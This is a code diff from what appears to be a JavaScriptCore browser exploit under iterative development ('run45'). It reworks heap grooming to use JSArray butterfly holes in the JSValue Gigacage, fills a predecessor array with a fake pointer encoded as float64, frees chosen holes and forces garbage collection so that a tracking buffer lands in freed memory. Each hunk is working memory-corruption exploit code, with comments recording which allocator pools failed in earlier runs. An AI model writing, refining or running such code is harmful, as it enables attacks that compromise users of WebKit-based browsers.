@@ -342,9 +342,13 @@ function hex(value) {
 }
 
 function buffer(size) {
-  // run42: String backing (WTF::StringImpl) lives in fastMalloc / bmalloc large-object pool,
-  // same as JSArray butterfly. ArrayBuffer backing lives in Gigacage (separate cage) — wrong pool.
-  return 'x'.repeat(size >> 1);
+  // run45: JSArray butterfly holes in JSValue Gigacage.
+  // String holes (fastMalloc, run42-44) proved wrong pool — arrlen always 65536.
+  // Clone outer-array butterfly lives in JSValue Gigacage; Array holes match.
+  const slots = Math.max(1, (size >> 3) - 1);
+  const a = new Array(slots);
+  for (let i = 0; i < slots; i++) a[i] = 1.5;
+  return a;
 }
 
 function allZero(bytes, start, end) {
@@ -902,9 +906,8 @@ function fillRawCellPointers(backing, pointer) {
     throw new Error("pointer-fill-verification-failed");
 }
 
-// run42: build predecessor as an immutable String of PREDECESSOR_SIZE bytes.
-// Each 8-byte qword = [low16, hi16, phigh16, 0] encoding the full 48-bit fakeAddress.
-// UTF-16 LE: 4 chars × 2 bytes = 8 bytes per qword.
+// run45: Array predecessor in JSValue Gigacage.
+// Fill with fakeAddress encoded as float64 for adjacency with finalHole butterfly.
 function buildPredecessorString(pointer) {
   const ph = Math.floor(pointer / 0x100000000);
   const pl = pointer - ph * 0x100000000;
@@ -918,16 +921,20 @@ function buildPredecessorString(pointer) {
     throw new Error("invalid-low48-fake-address");
   pointerLow = pl;
   pointerHigh = ph;
-  const unit = String.fromCharCode(pl & 0xffff, (pl >> 16) & 0xffff, ph & 0xffff, 0);
-  predecessorStr = unit.repeat(PREDECESSOR_SIZE >> 3);
-  if (predecessorStr.length !== PREDECESSOR_SIZE >> 1)
-    throw new Error("pointer-fill-verification-failed");
-  predecessorWords = { length: PREDECESSOR_SIZE >> 2 };
+  scratchWords[0] = pl;
+  scratchWords[1] = ph;
+  const fakeF64 = scratchDouble[0];
+  const slots = Math.max(1, (PREDECESSOR_SIZE >> 3) - 1);
+  const pred = new Array(slots);
+  for (let i = 0; i < slots; i++) pred[i] = fakeF64;
+  predecessorStr = pred;
+  predecessorWords = { length: slots * 2 };
   return predecessorStr;
 }
 
 function clearPredecessor() {
-  // run42: String predecessor is immutable; null refs so GC can collect.
+  // run45: Array predecessor; zero length before null so butterfly returns to cage.
+  if (predecessorStr !== null && predecessorStr.length) predecessorStr.length = 0;
   predecessorStr = null;
   predecessorWords = null;
 }
@@ -1257,13 +1264,11 @@ function runGroomAndLoad() {
   try {
     emit("SSV-GROOM-ENTER", `n=${DRAIN_COUNT}`);
 
-    // run42: String holes (WTF::StringImpl → fastMalloc / bmalloc large-object pool).
-    // ArrayBuffer holes lived in Gigacage (separate virtual cage from fastMalloc).
-    // JSArray butterfly lives in bmalloc large-object pool — same as WTF::StringImpl.
-    // Strings cannot be transferred via MessageChannel, so holes are freed by:
-    //   1. Dropping refs (holes[] cleared) inside port2.onmessage
-    //   2. Allocating pressure objects to push GC heap past threshold → full collection
-    //   3. loadHistoryCritical runs after, tracking buffer lands in freed finalHole space.
+    // run45: Array butterfly holes in JSValue Gigacage.
+    // String holes (fastMalloc, run42-44) proved wrong pool — arrlen always 65536.
+    // Clone outer-array butterfly lives in JSValue Gigacage; Array holes match.
+    // Freed by zeroing .length first so butterfly returns to cage before GC.
+    // Kick arrays (doubles) also in JSValue Gigacage — same pool fills → forces GC.
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
       keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
@@ -1277,8 +1282,8 @@ function runGroomAndLoad() {
       buffer(EARLY_HOLE_SIZE),     // [4] earlyHole
       buffer(GUARD_SIZE),          // [5] guard  — kept alive
     ];
-    // Predecessor allocated at position 7, contiguous with finalHole at position 8.
-    // buildPredecessorString encodes fakeAddress as UTF-16 qwords in the String backing.
+    // Predecessor: Array in JSValue Gigacage, contiguous with finalHole.
+    // buildPredecessorString fills Array with fakeAddress encoded as float64.
     const predecessor = buildPredecessorString(fakeAddress);
     holes.push(buffer(FINAL_HOLE_SIZE)); // [6] finalHole — freed, tracking buf lands here
 
@@ -1295,14 +1300,19 @@ function runGroomAndLoad() {
 
     const channel2 = new MessageChannel();
     channel2.port2.onmessage = function () {
-      // run44: drop refs then yield one event loop cycle so JSC incremental GC
-      // can begin collecting freed String holes before the pressure kick.
-      try { holes.length = 0; } catch (_) {}
+      // run45: zero freed holes' .length so butterfly storage returns to JSValue Gigacage,
+      // then drop refs. Seps/guard (indices 1,3,5) stay alive via keepAlive.
+      try {
+        if (holes[0]) holes[0].length = 0;
+        if (holes[2]) holes[2].length = 0;
+        if (holes[4]) holes[4].length = 0;
+        if (holes[6]) holes[6].length = 0;
+        holes.length = 0;
+      } catch (_) {}
       outerGraph = null;
       fillerGraph = null;
-      // setTimeout(0) gives JSC one idle task boundary → incremental GC opportunity.
-      // 60 × 400K doubles (~192 MB) on top of ~64 MB carrier = ~256 MB live,
-      // crossing the threshold and forcing a full collection of freed String holes.
+      // 60 × 400K doubles (~192 MB) all in JSValue Gigacage — same cage as holes.
+      // Filling the cage forces a full GC on freed butterfly storage.
       setTimeout(function () {
         try {
           const _kick = new Array(60);
